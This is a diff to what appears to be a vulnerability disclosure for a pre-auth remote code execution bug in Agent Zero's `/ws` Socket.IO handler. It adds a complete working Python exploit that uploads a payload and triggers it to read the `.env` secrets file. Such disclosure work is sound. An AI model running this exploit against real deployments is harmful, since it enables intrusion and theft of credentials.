@@ -4,7 +4,9 @@
 
 The Socket.IO `/ws` namespace of Agent Zero dynamically imports the WS handler modules named by the client-supplied `auth.handlers` field when a client connects. `_resolve_handler` concatenates `path` into `usr/api/{path}.py` without any path constraint, and the module is executed via `exec_module` before `_check_security` runs. An attacker can upload a `.py` file to `usr/uploads` via `/api/upload`, then connect to `/ws` with `auth.handlers` set to `../uploads/<name>` to execute arbitrary code in the Agent Zero process (unauthenticated by default; pre-auth).
 
-**CWE:** CWE-22, CWE-94 · **CVSS 3.1:** 9.8 (`CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`, default no-login deployment) · **Affected version:** agent0ai/agent-zero (main, 2026-12 snapshot) · **Repository:** https://github.com/agent0ai/agent-zero
+**CWE:** CWE-22, CWE-94 · **CVSS 3.1:** 9.8 (`CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`, default no-login deployment) · **Affected version:** agent0ai/agent-zero @ a6e41ca5330a (main, 2026-11-20) · **Repository:** https://github.com/agent0ai/agent-zero
+
+**Preconditions:** default deployment with no `AUTH_LOGIN` configured (Agent Zero's default); the attacker can reach the Web UI port (default `5000`; Docker exposes container port `80`, commonly mapped as e.g. `-p 127.0.0.1:5080:80`).
 
 ## vulnerability analysis
 
@@ -62,6 +64,21 @@ def import_module(file_path: str) -> ModuleType:
 **Origin check:** `validate_ws_origin` in `helpers/ws.py:81-158` only compares the Origin host:port with the request Host, so a scripted client can simply set them equal.
 
 ## Vulnerability reproduction
+
+### data packet (CSRF token + session cookie)
+
+```http
+GET /api/csrf_token HTTP/1.1
+Host: 127.0.0.1:5000
+Origin: http://127.0.0.1:5000
+Referer: http://127.0.0.1:5000/
+
+HTTP/1.1 200 OK
+Content-Type: application/json
+Set-Cookie: session=<flask-session>
+
+{"ok": true, "token": "gVGc8FoppqXsiFDLCqSW5QYOyHYSEhimzmHbGplsMpc", "runtime_id": "e0658b64d0dd4434"}
+```
 
 ### data packet (upload payload .py to usr/uploads)
 
@@ -142,4 +159,42 @@ A0_PERSISTENT_RUNTIME_ID=220b5fb5d8e522a7692ab50fd6ef1f8b
 DEFAULT_USER_UTC_OFFSET_MINUTES=0
 API_KEY_OTHER=sk-****
 AZ_POC_SECRET=HELLO_FROM_DOTENV_20261219
+```
+
+### PoC script
+
+Complete exploit (fetch CSRF token + session cookie, upload the `.py` payload, then trigger the import via `/ws`). Requires `pip install requests python-socketio`:
+
+```python
+import requests, socketio
+
+BASE = "http://127.0.0.1:5000"
+PAYLOAD = (
+    "import subprocess, pathlib\n"
+    "base = pathlib.Path(__file__).resolve().parents[2]\n"
+    "out = base / 'tmp' / 'azpoc_env_out.txt'\n"
+    "p = subprocess.run(['cmd','/c','type',str(base/'usr'/'.env')], capture_output=True, text=True, errors='replace')\n"
+    "out.write_text('RCE_OK' + chr(10) + (p.stdout or p.stderr), encoding='utf-8')\n"
+)
+
+s = requests.Session()
+s.headers.update({"Origin": BASE, "Referer": BASE + "/"})
+
+# 1) CSRF token + session cookie
+tok = s.get(BASE + "/api/csrf_token").json()["token"]
+
+# 2) upload .py payload into usr/uploads (no extension check)
+r = s.post(BASE + "/api/upload", headers={"X-CSRF-Token": tok},
+           files={"file": ("azpoc4.py", PAYLOAD.encode(), "text/x-python")})
+print("upload:", r.status_code)
+#   Linux/Docker: 200 {"filenames":["azpoc4.py"],...}
+#   Windows dev: 500 PermissionError after the file is written (fsync on dir) -- file still lands.
+
+# 3) Socket.IO /ws connect with auth.handlers traversal -> _resolve_handler -> exec_module
+sio = socketio.Client()
+sio.connect(BASE, namespaces=["/ws"],
+            auth={"handlers": ["../uploads/azpoc4"]},
+            headers={"Origin": BASE})
+sio.disconnect()
+# Result: <agent-zero base>/tmp/azpoc_env_out.txt contains RCE_OK + the output of `type usr\.env`
 ```
